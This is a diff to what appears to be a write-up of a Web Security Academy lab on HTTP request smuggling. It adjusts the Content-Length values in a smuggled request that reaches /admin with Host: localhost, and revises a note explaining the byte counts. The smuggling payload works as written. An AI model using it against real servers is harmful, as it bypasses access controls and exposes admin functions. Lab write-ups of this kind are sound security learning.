@@ -783,7 +783,7 @@ So we smuggle a request for the `/admin` path:
 POST / HTTP/1.1
 Host: 0a08006203ce0ed0828f9ca20092008a.web-security-academy.net
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 115
+Content-Length: 116
 Transfer-Encoding: chunked
 
 0
@@ -791,7 +791,7 @@ Transfer-Encoding: chunked
 GET /admin HTTP/1.1
 Host: localhost
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 5
+Content-Length: 10
 
 x=
 ```
@@ -800,7 +800,7 @@ x=
 
 **Note: the admin panel can only be accessed from localhost, so `Host: localhost` is required.**
 
-**Note: the official solution uses `Content-Length: 10`, but the minimum is 5 because only `\r\nx=` (4 characters) exist, and +1 as always = 5.**
+**Note: the official solution uses `Content-Length: 10`, which is used here as well; only `\r\nx=` (4 characters) exist in the inner body, the remaining bytes are read from the next request on the connection.**
 
 **Exploitation :**
 
